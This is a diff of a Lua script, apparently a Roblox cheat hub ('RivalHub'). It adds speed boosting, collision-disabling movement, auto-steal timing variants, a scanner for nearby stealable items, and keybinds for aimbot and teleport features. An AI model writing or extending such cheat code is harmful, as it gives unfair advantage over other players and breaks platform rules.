+                callback._softStealScanner = RunService.Heartbeat:Connect(function(dt)
+                    accumulator = accumulator + dt
+                    if accumulator < 0.2 then return end
+                    accumulator = 0
+                    if not callback._softStealScanning then
+                        return
+                    end
+                    callback:scanSoftStealAnimals()
+                end)
+            end
+            MVPVenixCarry.stopSoftStealScanner = function(self)
+                self._softStealScanning = false
+                if self._softStealScanner then
+                    self._softStealScanner:Disconnect()
+                    self._softStealScanner = nil
+                end
+            end
+            MVPVenixCarry.getNearestSoftStealAnimal = function(self, radius)
+                local character = LP.Character
+                if character then
+                    character = character:FindFirstChild("HumanoidRootPart") or character:FindFirstChild("UpperTorso")
+                end
+                if not character then
+                    return nil, _huge
+                end
+                local softStealAnimals = self._softStealAnimals
+                local position = character.Position
+                local bestDistance = _huge
+                local animals = nil
+                for i = 1, #softStealAnimals do
+                    local rootPart = softStealAnimals[i]
+                    if rootPart.worldPosition then
+                        local dx = position.X - rootPart.worldPosition.X
+                        local dy = position.Y - rootPart.worldPosition.Y
+                        local dz = position.Z - rootPart.worldPosition.Z
+                        local distance = _sqrt(dx * dx + dy * dy + dz * dz)
+                        if distance < bestDistance then
+                            bestDistance = distance
+                            animals = rootPart
+                        end
+                    end
+                end
+                if radius and bestDistance > radius then
+                    return nil, bestDistance
+                end
+                return animals, bestDistance
+            end
+            MVPVenixCarry.updateMovement = function(self, deltaTime)
+                local character = LP.Character
+                if not character then
+                    return
+                end
+                local humanoidRootPart = character:FindFirstChild("HumanoidRootPart")
+                local humanoid = character:FindFirstChildOfClass("Humanoid")
+                if not humanoidRootPart or not humanoid or humanoid.Health <= 0 then
+                    return
+                end
+                local speed = self:getActiveSpeed()
+                local moveDirection = humanoid.MoveDirection
+                local moving = moveDirection.Magnitude > 0.1
+                local unit = nil
+                if moving then
+                    if not self._rayParams then
+                        self._rayParams = _RayParams_new()
+                        self._rayParams.FilterType = Enum.RaycastFilterType.Exclude
+                        self._rayFilter = {}
+                        self._rayFilterTime = 0
+                    end
+                    local now = _tick()
+                    if now - self._rayFilterTime > 1 then
+                        self._rayFilterTime = now
+                        local rayFilter = self._rayFilter
+                        while #rayFilter > 0 do
+                            rayFilter[#rayFilter] = nil
+                        end
+                        rayFilter[1] = character
+                        local plist = _GetPlayersCached()
+                        for i = 1, #plist do
+                            local p = plist[i]
+                            if p.Character then
+                                rayFilter[#rayFilter + 1] = p.Character
+                            end
+                        end
+                        self._rayParams.FilterDescendantsInstances = rayFilter
+                    else
+                        local rayFilter = self._rayFilter
+                        local found = false
+                        for i = 1, #rayFilter do
+                            if rayFilter[i] == character then
+                                found = true
+                                break
+                            end
+                        end
+                        if not found then
+                            rayFilter[1] = character
+                            self._rayParams.FilterDescendantsInstances = rayFilter
+                        end
+                    end
+                    local unit2 = _V3new(moveDirection.X, 0, moveDirection.Z).Unit
+                    local rayParams = self._rayParams
+                    local hit =
+                        Workspace:Raycast(humanoidRootPart.Position + _V3new(0, 1, 0), unit2 * 2.5, rayParams)
+                    local canCollide = hit and hit.Instance and hit.Instance.CanCollide
+                    unit = nil
+                    if canCollide then
+                        local nf = _V3new(hit.Normal.X, 0, hit.Normal.Z)
+                        unit = nil
+                        if nf.Magnitude > 0.7 then
+                            unit = nf.Unit
+                        end
+                    end
+                end
+                local hVelocity =
+                    _V3new(humanoidRootPart.AssemblyLinearVelocity.X, 0, humanoidRootPart.AssemblyLinearVelocity.Z)
+                local blocked = unit ~= nil or moving and hVelocity.Magnitude < 2
+                if blocked then
+                    for _, child in ipairs(character:GetChildren()) do
+                        if child:IsA("Model") then
+                            for _, descendant in ipairs(child:GetDescendants()) do
+                                if descendant:IsA("BasePart") and descendant.CanCollide then
+                                    descendant.CanCollide = false
+                                end
+                            end
+                        end
+                    end
+                    for _, name in ipairs({
+                        "Carrying",
+                        "IsCarrying",
+                        "Grabbed",
+                        "Holding",
+                        "StealHold",
+                        "HasGrab",
+                    }) do
+                        local instance = character:FindFirstChild(name)
+                        if
+                            instance
+                            and instance:IsA("ObjectValue")
+                            and instance.Value
+                            and instance.Value:IsA("Model")
+                        then
+                            for _, descendant in ipairs(instance.Value:GetDescendants()) do
+                                if descendant:IsA("BasePart") and descendant.CanCollide then
+                                    descendant.CanCollide = false
+                                end
+                            end
+                        end
+                    end
+                end
+                local state = humanoid:GetState()
+                if
+                    not (
+                        state == Enum.HumanoidStateType.Physics
+                        or state == Enum.HumanoidStateType.Ragdoll
+                        or state == Enum.HumanoidStateType.FallingDown
+                        or self._dropInProgress
+                        or self._batAimbotToggled
+                    )
+                then
+                    if not MVPVenixCarry._lvBoost or MVPVenixCarry._lvBoost.Parent ~= humanoidRootPart then
+                        setupLV(humanoidRootPart)
+                    end
+                    local lvBoost = MVPVenixCarry._lvBoost
+                    if lvBoost then
+                        if not lvBoost.Enabled then
+                            lvBoost.Enabled = true
+                        end
+                        if 0.1 < moveDirection.Magnitude then
+                            local unit2 = _V3new(moveDirection.X, 0, moveDirection.Z).Unit
+                            if unit then
+                                local wanted = unit2 * speed
+                                local along = wanted - unit * wanted:Dot(unit)
+                                if along.Magnitude < 0.5 then
+                                    lvBoost.PlaneVelocity = Vector2.zero
+                                else
+                                    lvBoost.PlaneVelocity = Vector2.new(along.X, along.Z)
+                                end
+                            else
+                                lvBoost.PlaneVelocity = Vector2.new(unit2.X * speed, unit2.Z * speed)
+                            end
+                        else
+                            lvBoost.PlaneVelocity = Vector2.zero
+                        end
+                        if blocked then
+                            self._blockedTime = self._blockedTime + (deltaTime or 0.016)
+                        else
+                            self._blockedTime = 0
+                        end
+                        if self._blockedTime > 0.35 then
+                            if lvBoost.MaxForce ~= self._freeForce then
+                                lvBoost.MaxForce = self._freeForce
+                            end
+                        elseif lvBoost.MaxForce ~= self._maxForce then
+                            lvBoost.MaxForce = self._maxForce
+                        end
+                    end
+                elseif MVPVenixCarry._lvBoost then
+                    MVPVenixCarry._lvBoost.PlaneVelocity = Vector2.zero
+                    if MVPVenixCarry._lvBoost.Enabled then
+                        MVPVenixCarry._lvBoost.Enabled = false
+                    end
+                end
+            end
+            MVPVenixCarry.start = function(deltaTime236)
+                if deltaTime236._heartbeatConn then
+                    return
+                end
+                deltaTime236._heartbeatConn = RunService.Heartbeat:Connect(function(deltaTime)
+                    if _mySession ~= _G.RivalHubSession then deltaTime236:stop(); return end
+                    deltaTime236.normalSpeed = NS
+                    deltaTime236.carrySpeed = CS
+                    deltaTime236.laggerSpeed = LAGGER_SPEED
+                    deltaTime236.laggerCarrySpeed = LAGGER_CARRY_SPEED
+                    deltaTime236.speedToggled = speedMode
+                    deltaTime236.laggerMode = laggerCarryToggled and 2 or (laggerToggled and 1 or 0)
+                    deltaTime236._state = {autoLeftEnabled = autoLeftEnabled, autoRightEnabled = autoRightEnabled}
+                    deltaTime236._dropInProgress = dropActive or _G.IsDropping or autoLeftEnabled or autoRightEnabled
+                    deltaTime236._batAimbotToggled = autoBatEnabled or TPBatState.enabled
+                        or (_G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2())
+                    deltaTime236:updateMovement(deltaTime)
+                end)
+                if deltaTime236.softStealEnabled then
+                    deltaTime236:startSoftStealScanner()
+                end
+                print("[CarrySystem] Activado")
+            end
+            MVPVenixCarry.stop = function(self)
+                if self._heartbeatConn then
+                    self._heartbeatConn:Disconnect()
+                    self._heartbeatConn = nil
+                end
+                self:stopSoftStealScanner()
+                destroyLV()
+                self.softStealLatched = false
+                print("[CarrySystem] Desactivado")
+            end
+        end
+    MVPVenixCarry.setNormalSpeed = function(self, value)
+        self.normalSpeed = _clamp(value, 1, 500)
+    end
+    MVPVenixCarry.setCarrySpeed = function(self, value)
+        self.carrySpeed = _clamp(value, 1, 500)
+    end
+    MVPVenixCarry.setLaggerSpeed = function(self, value)
+        self.laggerSpeed = _clamp(value, 0.1, 500)
+    end
+    MVPVenixCarry.setLaggerCarrySpeed = function(self, value)
+        self.laggerCarrySpeed = _clamp(value, 0.1, 500)
+    end
+    MVPVenixCarry.setSoftStealSpeed = function(self, value)
+        self.softStealSpeed = _clamp(value, 1, 500)
+    end
+    MVPVenixCarry.setSoftStealRadius = function(self, value)
+        self.softStealRadius = _clamp(value, 1, 200)
+    end
+    MVPVenixCarry.toggleCarryMode = function(self)
+        self.speedToggled = not self.speedToggled
+    end
+    MVPVenixCarry.setLaggerMode = function(self, mode)
+        if mode == 0 then
+            self.laggerMode = 0
+        elseif mode == 1 then
+            self.laggerMode = 1
+        elseif mode == 2 then
+            self.laggerMode = 2
+        end
+    end
+    MVPVenixCarry.toggleLaggerMode = function(self)
+        if self.laggerMode == 0 then
+            self.laggerMode = 1
+        elseif self.laggerMode == 1 then
+            self.laggerMode = 2
+        else
+            self.laggerMode = 0
+        end
+    end
+    MVPVenixCarry.setSoftStealEnabled = function(self, softStealEnabled)
+        self.softStealEnabled = softStealEnabled
+        if softStealEnabled then
+            self:startSoftStealScanner()
+        else
+            self:stopSoftStealScanner()
+            self.softStealLatched = false
+        end
+    end
+    MVPVenixCarry.toggleSoftSteal = function(self)
+        self:setSoftStealEnabled(not self.softStealEnabled)
+    end
+    MVPVenixCarry.isRunning = function(self)
+        return self._heartbeatConn ~= nil
+    end
+    MVPVenixCarry.getCurrentSpeed = function(self)
+        return self:getActiveSpeed()
+    end
 
 ANIM_PACKS = {
     ["Zombie"] = { idle1="rbxassetid://616158929", idle2="rbxassetid://616160636", walk="rbxassetid://616168032", run="rbxassetid://616163682", jump="rbxassetid://616161997", fall="rbxassetid://616157476", climb="rbxassetid://616156119", swim="rbxassetid://616165109", swimidle="rbxassetid://616166655" },
+    ["Ninja"] = { idle1="rbxassetid://656117400", idle2="rbxassetid://656117400", walk="rbxassetid://656121766", run="rbxassetid://656118852", jump="rbxassetid://656117878", fall="rbxassetid://656115606", climb="rbxassetid://656114359", swim="rbxassetid://656117400", swimidle="rbxassetid://656117400" },
     ["Knight"] = { idle1="rbxassetid://657595757", idle2="rbxassetid://657595757", walk="rbxassetid://657552124", run="rbxassetid://657564596", jump="rbxassetid://658409194", fall="rbxassetid://657600338", climb="rbxassetid://658360781", swim="rbxassetid://657595757", swimidle="rbxassetid://657595757" },
     ["Elder"] = { idle1="rbxassetid://845397899", idle2="rbxassetid://845397899", walk="rbxassetid://845403856", run="rbxassetid://845386501", jump="rbxassetid://845398858", fall="rbxassetid://845397673", climb="rbxassetid://845392038", swim="rbxassetid://845397899", swimidle="rbxassetid://845397899" },
+    ["Levitate"] = { idle1="rbxassetid://616006778", idle2="rbxassetid://616006778", walk="rbxassetid://616013216", run="rbxassetid://616013216", jump="rbxassetid://616008936", fall="rbxassetid://616005863", climb="rbxassetid://616003713", swim="rbxassetid://616006778", swimidle="rbxassetid://616006778" },
     ["Astronaut"] = { idle1="rbxassetid://891621366", idle2="rbxassetid://891621366", walk="rbxassetid://891636393", run="rbxassetid://891636393", jump="rbxassetid://891627522", fall="rbxassetid://891617961", climb="rbxassetid://891609353", swim="rbxassetid://891621366", swimidle="rbxassetid://891621366" },
     ["Pirate"] = { idle1="rbxassetid://750781874", idle2="rbxassetid://750781874", walk="rbxassetid://750785693", run="rbxassetid://750783738", jump="rbxassetid://750782230", fall="rbxassetid://750780242", climb="rbxassetid://750779899", swim="rbxassetid://750781874", swimidle="rbxassetid://750781874" },
     ["Toy"] = { idle1="rbxassetid://782841498", idle2="rbxassetid://782841498", walk="rbxassetid://782843345", run="rbxassetid://782842708", jump="rbxassetid://782847020", fall="rbxassetid://782846423", climb="rbxassetid://782843869", swim="rbxassetid://782841498", swimidle="rbxassetid://782841498" },
@@ -1531,24 +3095,7 @@ ANIM_PACKS = {
     ["Stylish"] = { idle1="rbxassetid://616136790", idle2="rbxassetid://616136790", walk="rbxassetid://616146177", run="rbxassetid://616140816", jump="rbxassetid://616139451", fall="rbxassetid://616134815", climb="rbxassetid://616133594", swim="rbxassetid://616136790", swimidle="rbxassetid://616136790" },
 }
 
-ANIM_PACKS["Adidas Sports"] = {idle1="rbxassetid://18537376492", idle2="rbxassetid://18537371272", walk="rbxassetid://18537392113", run="rbxassetid://18537384940", jump="rbxassetid://18537380791", fall="rbxassetid://18537367238", climb="rbxassetid://18537363391", swim="rbxassetid://18537389531", swimidle="rbxassetid://18537387180"}
-ANIM_PACKS["Adidas Community"] = {idle1="rbxassetid://122257458498464", idle2="rbxassetid://102357151005774", walk="rbxassetid://122150855457006", run="rbxassetid://82598234841035", jump="rbxassetid://75290611992385", fall="rbxassetid://98600215928904", climb="rbxassetid://88763136693023", swim="rbxassetid://133308483266208", swimidle="rbxassetid://109346520324160"}
-ANIM_PACKS["Adidas Aura"] = {idle1="rbxassetid://110211186840347", idle2="rbxassetid://114191137265065", walk="rbxassetid://83842218823011", run="rbxassetid://118320322718866", jump="rbxassetid://109996626521204", fall="rbxassetid://95603166884636", climb="rbxassetid://97824616490448", swim="rbxassetid://134530128383903", swimidle="rbxassetid://94922130551805"}
-ANIM_PACKS["Wicked Popular"] = {idle1="rbxassetid://118832222982049", idle2="rbxassetid://76049494037641", walk="rbxassetid://92072849924640", run="rbxassetid://72301599441680", jump="rbxassetid://104325245285198", fall="rbxassetid://121152442762481", climb="rbxassetid://131326830509784", swim="rbxassetid://99384245425157", swimidle="rbxassetid://113199415118199"}
-ANIM_PACKS["Dancing Through Life"] = {idle1="rbxassetid://92849173543269", idle2="rbxassetid://132238900951109", walk="rbxassetid://73718308412641", run="rbxassetid://135515454877967", jump="rbxassetid://78508480717326", fall="rbxassetid://78147885297412", climb="rbxassetid://129447497744818", swim="rbxassetid://110657013921774", swimidle="rbxassetid://129183123083281"}
-ANIM_PACKS["Catwalk Glam"] = {idle1="rbxassetid://133806214992291", idle2="rbxassetid://94970088341563", walk="rbxassetid://109168724482748", run="rbxassetid://81024476153754", jump="rbxassetid://116936326516985", fall="rbxassetid://92294537340807", climb="rbxassetid://119377220967554", swim="rbxassetid://134591743181628", swimidle="rbxassetid://98854111361360"}
-ANIM_PACKS["No Boundaries"] = {idle1="rbxassetid://18747067405", idle2="rbxassetid://18747063918", walk="rbxassetid://18747074203", run="rbxassetid://18747070484", jump="rbxassetid://18747069148", fall="rbxassetid://18747062535", climb="rbxassetid://18747060903", swim="rbxassetid://18747073181", swimidle="rbxassetid://18747071682"}
-ANIM_PACKS["Amazon Unboxed"] = {idle1="rbxassetid://98281136301627", idle2="rbxassetid://98281136301627", walk="rbxassetid://90478085024465", run="rbxassetid://134824450619865", jump="rbxassetid://121454505477205", fall="rbxassetid://94788218468396", climb="rbxassetid://121145883950231", swim="rbxassetid://105962919001086", swimidle="rbxassetid://129126268464847"}
-ANIM_PACKS["NFL"] = {idle1="rbxassetid://92080889861410", idle2="rbxassetid://74451233229259", walk="rbxassetid://110358958299415", run="rbxassetid://117333533048078", jump="rbxassetid://119846112151352", fall="rbxassetid://129773241321032", climb="rbxassetid://134630013742019", swim="rbxassetid://132697394189921", swimidle="rbxassetid://79090109939093"}
-ANIM_PACKS["Mage"] = {idle1="rbxassetid://10921144709", idle2="rbxassetid://10921145797", walk="rbxassetid://10921152678", run="rbxassetid://10921148209", jump="rbxassetid://10921149743", fall="rbxassetid://10921148939", climb="rbxassetid://10921143404", swim="rbxassetid://10921150788", swimidle="rbxassetid://10921151661"}
-ANIM_PACKS["Superhero"] = {idle1="rbxassetid://10921288909", idle2="rbxassetid://10921290167", walk="rbxassetid://10921298616", run="rbxassetid://10921291831", jump="rbxassetid://10921294559", fall="rbxassetid://10921293373", climb="rbxassetid://10921286911", swim="rbxassetid://10921295495", swimidle="rbxassetid://10921297391"}
-ANIM_PACKS["Robot"] = {idle1="rbxassetid://616088211", idle2="rbxassetid://616089559", walk="rbxassetid://616095330", run="rbxassetid://616091570", jump="rbxassetid://616090535", fall="rbxassetid://616087089", climb="rbxassetid://616086039", swim="rbxassetid://616092998", swimidle="rbxassetid://616094091"}
-ANIM_PACKS["Bubbly"] = {idle1="rbxassetid://910004836", idle2="rbxassetid://910009958", walk="rbxassetid://910034870", run="rbxassetid://910025107", jump="rbxassetid://910016857", fall="rbxassetid://910001910", climb="rbxassetid://909997997", swim="rbxassetid://910028158", swimidle="rbxassetid://910030921"}
-ANIM_PACKS["Cartoon"] = {idle1="rbxassetid://742637544", idle2="rbxassetid://742638445", walk="rbxassetid://742640026", run="rbxassetid://742638842", jump="rbxassetid://742637942", fall="rbxassetid://742637151", climb="rbxassetid://742636889", swim="rbxassetid://742639220", swimidle="rbxassetid://742639812"}
-ANIM_PACKS["Ninja"] = {idle1="rbxassetid://656117400", idle2="rbxassetid://656117400", walk="rbxassetid://656121766", run="rbxassetid://656118852", jump="rbxassetid://656117878", fall="rbxassetid://656115606", climb="rbxassetid://656114359", swim="rbxassetid://656119721", swimidle="rbxassetid://656121397"}
-ANIM_PACKS["Levitate"] = {idle1="rbxassetid://616006778", idle2="rbxassetid://616006778", walk="rbxassetid://616013216", run="rbxassetid://616013216", jump="rbxassetid://616008936", fall="rbxassetid://616005863", climb="rbxassetid://616003713", swim="rbxassetid://616011509", swimidle="rbxassetid://616012453"}
-
-ANIM_PACK_ORDER = {{"OFF", "OFF"}, {"Adidas Sports", "Adidas Sports"}, {"Adidas Community", "Adidas Community"}, {"Adidas Aura", "Adidas Aura"}, {"Amazon Unboxed", "Amazon Unboxed"}, {"Astronaut", "Astronaut"}, {"Bubbly", "Bubbly"}, {"Cartoon", "Cartoon"}, {"Catwalk Glam", "Catwalk Glam"}, {"Dancing Through Life", "Dancing Through Life"}, {"Elder", "Elder"}, {"Knight", "Knight"}, {"Levitate", "Levitate"}, {"Mage", "Mage"}, {"NFL", "NFL"}, {"Ninja", "Ninja"}, {"No Boundaries", "No Boundaries"}, {"Pirate", "Pirate"}, {"Robot", "Robot"}, {"Rthro", "Rthro"}, {"Stylish", "Stylish"}, {"Superhero", "Superhero"}, {"Toy", "Toy"}, {"Vampire", "Vampire"}, {"Werewolf", "Werewolf"}, {"Wicked Popular", "Wicked Popular"}, {"Zombie", "Zombie"}}
+ANIM_PACK_ORDER = {{"Off", "Off"}, {"Zombie", "Zombie"}, {"Ninja", "Ninja"}, {"Knight", "Knight"}, {"Elder", "Elder"}, {"Levitate", "Levitate"}, {"Astronaut", "Astronaut"}, {"Pirate", "Pirate"}, {"Toy", "Toy"}, {"Vampire", "Vampire"}, {"Werewolf", "Werewolf"}, {"Rthro", "Rthro"}, {"Stylish", "Stylish"}}
 
 local function isPackAnim(id)
     for _, pack in pairs(ANIM_PACKS) do
@@ -1580,80 +3127,80 @@ end
 local function applyAnimPack(packName)
     currentAnimPack = packName
     if animSelectorLabel then animSelectorLabel.Text = packName end
-    local char = LP.Character
-    local animate = char and char:FindFirstChild("Animate")
-    if packName == "OFF" then
-        if originalTryardAnims and animate then
-            local function setId(obj, id) if obj and id then obj.AnimationId = id end end
-            setId(animate.idle and animate.idle.Animation1, originalTryardAnims.idle1)
-            setId(animate.idle and animate.idle.Animation2, originalTryardAnims.idle2)
-            setId(animate.walk and animate.walk.WalkAnim, originalTryardAnims.walk)
-            setId(animate.run and animate.run.RunAnim, originalTryardAnims.run)
-            setId(animate.jump and animate.jump.JumpAnim, originalTryardAnims.jump)
-            setId(animate.fall and animate.fall.FallAnim, originalTryardAnims.fall)
-            setId(animate.climb and animate.climb.ClimbAnim, originalTryardAnims.climb)
-            setId(animate.swim and animate.swim.Swim, originalTryardAnims.swim)
-            setId(animate.swimidle and animate.swimidle.SwimIdle, originalTryardAnims.swimidle)
+    if packName == "Off" then
+        if originalTryardAnims and LP.Character then
+            local animate = LP.Character:FindFirstChild("Animate")
+            if animate then
+                local function s(obj,id) if obj then obj.AnimationId = id end end
+                s(animate.idle and animate.idle.Animation1, originalTryardAnims.idle1)
+                s(animate.idle and animate.idle.Animation2, originalTryardAnims.idle2)
+                s(animate.walk and animate.walk.WalkAnim, originalTryardAnims.walk)
+                s(animate.run  and animate.run.RunAnim,   originalTryardAnims.run)
+                s(animate.jump and animate.jump.JumpAnim, originalTryardAnims.jump)
+                s(animate.fall and animate.fall.FallAnim, originalTryardAnims.fall)
+                s(animate.climb and animate.climb.ClimbAnim, originalTryardAnims.climb)
+                s(animate.swim and animate.swim.Swim, originalTryardAnims.swim)
+                s(animate.swimidle and animate.swimidle.SwimIdle, originalTryardAnims.swimidle)
+            end
         end
-    else
-        local pack = ANIM_PACKS[packName]
-        if not pack then return end
-        if not originalTryardAnims and char then saveOriginalAnims(char) end
-        if animate then
-            local function setId(obj, id) if obj and id then obj.AnimationId = id end end
-            setId(animate.idle and animate.idle.Animation1, pack.idle1)
-            setId(animate.idle and animate.idle.Animation2, pack.idle2)
-            setId(animate.walk and animate.walk.WalkAnim, pack.walk)
-            setId(animate.run and animate.run.RunAnim, pack.run)
-            setId(animate.jump and animate.jump.JumpAnim, pack.jump)
-            setId(animate.fall and animate.fall.FallAnim, pack.fall)
-            setId(animate.climb and animate.climb.ClimbAnim, pack.climb)
-            setId(animate.swim and animate.swim.Swim, pack.swim)
-            setId(animate.swimidle and animate.swimidle.SwimIdle, pack.swimidle)
-        end
+        if tryardHeartbeatConn then tryardHeartbeatConn:Disconnect(); tryardHeartbeatConn = nil end
+        return
     end
-    if char and animate then
-        local hum = char:FindFirstChildOfClass("Humanoid")
-        if hum then
-            for _, track in ipairs(hum:GetPlayingAnimationTracks()) do pcall(function() track:Stop(0) end) end
-        end
-        pcall(function() animate.Disabled = true; task.wait(); animate.Disabled = false end)
-        if hum then pcall(function() hum:ChangeState(Enum.HumanoidStateType.Running) end) end
-    end
+    local pack = ANIM_PACKS[packName]
+    if not pack then return end
+    if tryardHeartbeatConn then tryardHeartbeatConn:Disconnect() end
+    tryardHeartbeatConn = RunService.Heartbeat:Connect(function()
+        local c = LP.Character
+        if not c then return end
+        local animate = c:FindFirstChild("Animate")
+        if not animate then return end
+        local function s(obj,id) if obj then obj.AnimationId = id end end
+        s(animate.idle and animate.idle.Animation1, pack.idle1)
+        s(animate.idle and animate.idle.Animation2, pack.idle2)
+        s(animate.walk and animate.walk.WalkAnim, pack.walk)
+        s(animate.run  and animate.run.RunAnim,   pack.run)
+        s(animate.jump and animate.jump.JumpAnim, pack.jump)
+        s(animate.fall and animate.fall.FallAnim, pack.fall)
+        s(animate.climb and animate.climb.ClimbAnim, pack.climb)
+        s(animate.swim and animate.swim.Swim, pack.swim)
+        s(animate.swimidle and animate.swimidle.SwimIdle, pack.swimidle)
+    end)
 end
 
 local function startAnimPack(packName)
     local char = LP.Character
-    if char then saveOriginalAnims(char) end
-    applyAnimPack(packName)
+    if char then
+        saveOriginalAnims(char)
+        applyAnimPack(packName)
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if hum then
+            for _, track in ipairs(hum:GetPlayingAnimationTracks()) do track:Stop(0) end
+            hum:ChangeState(Enum.HumanoidStateType.Running)
+        end
+    else
+        applyAnimPack(packName)
+    end
     currentAnimPack = packName
-    if saveAllSettings then saveAllSettings() end
 end
 
 local function stopAnimPack()
-    currentAnimPack = "OFF"
-    if animSelectorLabel then animSelectorLabel.Text = "OFF" end
-    applyAnimPack("OFF")
-    if saveAllSettings then saveAllSettings() end
+    currentAnimPack = "Off"
+    if animSelectorLabel then animSelectorLabel.Text = "Off" end
+    applyAnimPack("Off")
 end
 
-hubConnect(LP.CharacterAdded, function(char)
-    task.wait(0.2)
-    if currentAnimPack ~= "OFF" and ANIM_PACKS[currentAnimPack] then
-        saveOriginalAnims(char)
-        applyAnimPack(currentAnimPack)
-    end
-end)
-
 DEFAULT_KB = {
-    DropBrainrot = {kb = Enum.KeyCode.Unknown, gp = nil},
-    AutoLeft     = {kb = Enum.KeyCode.Unknown, gp = nil},
-    AutoRight    = {kb = Enum.KeyCode.Unknown, gp = nil},
-    AutoBat      = {kb = Enum.KeyCode.Unknown, gp = nil},
-    TPFloor      = {kb = Enum.KeyCode.Unknown, gp = nil},
-    CarryToggle  = {kb = Enum.KeyCode.Unknown, gp = nil},
-    LaggerMode   = {kb = Enum.KeyCode.Unknown, gp = nil},
-    InstaReset   = {kb = Enum.KeyCode.Unknown, gp = nil},
+    DropBrainrot = {kb = Enum.KeyCode.X, gp = nil},
+    AutoLeft     = {kb = Enum.KeyCode.Z, gp = nil},
+    AutoRight    = {kb = Enum.KeyCode.C, gp = nil},
+    AutoBat      = {kb = Enum.KeyCode.E, gp = nil},
+    TPFloor      = {kb = Enum.KeyCode.F, gp = nil},
+    InstantReset = {kb = Enum.KeyCode.P, gp = nil},
+    GuiHide      = {kb = Enum.KeyCode.LeftControl, gp = nil},
+    CarryToggle  = {kb = Enum.KeyCode.Q, gp = nil},
+    LaggerMode   = {kb = Enum.KeyCode.R, gp = nil},
+    BatV2        = {kb = Enum.KeyCode.V, gp = nil},
+    Float        = {kb = Enum.KeyCode.G, gp = nil},
 }
 
 KB = {
@@ -1662,647 +3209,385 @@ KB = {
     AutoRight    = {kb = DEFAULT_KB.AutoRight.kb, gp = DEFAULT_KB.AutoRight.gp},
     AutoBat      = {kb = DEFAULT_KB.AutoBat.kb, gp = DEFAULT_KB.AutoBat.gp},
     TPFloor      = {kb = DEFAULT_KB.TPFloor.kb, gp = DEFAULT_KB.TPFloor.gp},
+    InstantReset = {kb = DEFAULT_KB.InstantReset.kb, gp = DEFAULT_KB.InstantReset.gp},
+    GuiHide      = {kb = DEFAULT_KB.GuiHide.kb, gp = DEFAULT_KB.GuiHide.gp},
     CarryToggle  = {kb = DEFAULT_KB.CarryToggle.kb, gp = DEFAULT_KB.CarryToggle.gp},
     LaggerMode   = {kb = DEFAULT_KB.LaggerMode.kb, gp = DEFAULT_KB.LaggerMode.gp},
-    InstaReset   = {kb = DEFAULT_KB.InstaReset.kb, gp = DEFAULT_KB.InstaReset.gp},
+    BatV2        = {kb = DEFAULT_KB.BatV2.kb, gp = DEFAULT_KB.BatV2.gp},
+    Float        = {kb = DEFAULT_KB.Float.kb, gp = DEFAULT_KB.Float.gp},
 }
 
 _isResetting = false
 _lastSavedJSON = nil
 _isLoading = false
+_bootComplete = false
 
-CONFIG = { AUTO_STEAL_ENABLED = false, STEAL_RANGE = 61 }
+CONFIG = {
+    AUTO_STEAL_ENABLED = false,
+    STEAL_RANGE = 61,
+    HOLD_MIN = 0.05,
+    HOLD_MAX = 0.15,
+    ENTRY_DELAY = 0.1,
+    COOLDOWN = 0.2,
+    PRIME_RANGE = 60,
+}
 
+local plots = workspace:FindFirstChild("Plots")
 local stealConnection = nil
 
 local Steal = {
     AutoStealEnabled = false,
     StealRadius = CONFIG.STEAL_RANGE,
-    TriggerRadius = 14,
     StealDuration = 1.3,
-    StealDelay = 0.04,
-    Mode = "NX1",
+    StealDelay = 0.25,
+    Data = {}
 }
 
+local isStealing = false
+local autoStealMode = "75"
+local autoStealVariant = 1
+local autoStealGeneration = 0
+autoStealStartedAt = 0
+autoStealLastActivity = _tick()
+autoStealSupervisorConn = nil
+local AUTO_STEAL_VARIANT_NAMES = {"75", "80", "85", "90", "V3", "Semi"}
+local function setAutoStealMode(mode)
+    autoStealVariant = 1
+    if mode == "V2" then mode = "80" elseif mode == "V1" then mode = "75" end
+    for i, name in ipairs(AUTO_STEAL_VARIANT_NAMES) do
+        if name == tostring(mode) then autoStealVariant = i; break end
+    end
+    autoStealMode = AUTO_STEAL_VARIANT_NAMES[autoStealVariant]
+end
+local function getAutoStealDuration()
+    local factors = {0.75, 0.80, 0.85, 0.90, 1, 1}
+    return Steal.StealDuration * factors[autoStealVariant]
+end
 local autoGrabSetDelayRadius = 9
+local autoGrabStopTime = 0.96
 local autoGrabStopEnabled = true
 
-do
-    local ReplicatedStorageS = game:GetService("ReplicatedStorage")
-
-    local DEFAULT_RADIUS, DEFAULT_DURATION, DEFAULT_DELAY = 70, 1.3, 0.02
-    local LIST_MAX_AGE, LIST_EMPTY_AGE, LIST_DIRTY_AGE = 1, 0.05, 0.02
-    local LEASH_FACTOR = 1.15
-    local MAX_SKIP = 0.35
-    local FLASH_TIME = 0.15
-    local PAUSE_TIMEOUT = 2.2
-
-    local STATES = {
-        idle = {fill = 0}, searching = {fill = 0},
-        stolen = {fill = 1}, missed = {fill = 0},
-    }
-
-    local Scan = {
-        generation = 0, busy = false, busySince = 0, confirming = false,
-        nextPrefetch = 0, cooldownUntil = 0,
-        list = {}, listAt = 0, dirty = true,
-        watchRoot = nil, watch = {},
-        callbacks = setmetatable({}, {__mode = "k"}),
-        skip = setmetatable({}, {__mode = "k"}),
-        fails = setmetatable({}, {__mode = "k"}),
-        holdOrig = setmetatable({}, {__mode = "k"}),
-    }
-    local ui = {state = nil, flashUntil = 0}
-    local stealRemote = nil
-
-    local function number(value, minimum, maximum, fallback)
-        local n = tonumber(value)
-        if not n or n ~= n then n = fallback end
-        return math.clamp(n, minimum, maximum)
+local _plotsCache = nil
+local _plotsCacheTime = 0
+local function getPlotsRoot()
+    local now = _tick()
+    if _plotsCache and now - _plotsCacheTime < 2 and _plotsCache.Parent then
+        return _plotsCache
     end
+    _plotsCache = workspace:FindFirstChild("Plots")
+    _plotsCacheTime = now
+    return _plotsCache
+end
 
-    local function getRootS(character)
-        return character and (character:FindFirstChild("HumanoidRootPart") or character:FindFirstChild("UpperTorso"))
-    end
-
-    local function isCarrying()
-        return LP:GetAttribute("Stealing") == true
-    end
-
-    local function canAct(humanoid)
-        if not humanoid or humanoid.Health <= 0 then return false end
-        if antiRagdollMode == "on" then return true end
-        local ok, ragdolled = pcall(_isRagdollState, humanoid)
-        return ok and not ragdolled
-    end
-
-    local function showState(state, force)
-        if ui.state == state and not force then return end
-        ui.state = state
-        local info = STATES[state]
-        local fill = progressFill
-        if fill and fill.Parent then setProgressTarget(info.fill or 0) end
-        local label = progressPct
-        if label and label.Parent then label.Text = "0%" end
-    end
-
-    local function showProgress(progress)
